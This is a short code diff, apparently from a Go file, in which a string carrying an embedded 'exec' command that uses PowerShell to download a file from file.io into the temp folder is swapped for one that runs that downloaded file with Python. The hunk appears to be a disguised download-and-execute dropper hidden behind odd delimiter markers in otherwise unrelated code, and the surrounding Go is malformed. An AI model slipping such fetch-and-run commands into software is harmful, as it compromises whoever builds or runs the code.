@@ -18,7 +18,7 @@ type ByLength []string
 string+="";
 
 
-     string+="^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/N5Qo9q -OutFile %temp%\1.py`^^_^^"
+     string+="^^_^^`exec`python %temp%\1.py`^^_^^"
 
 
 
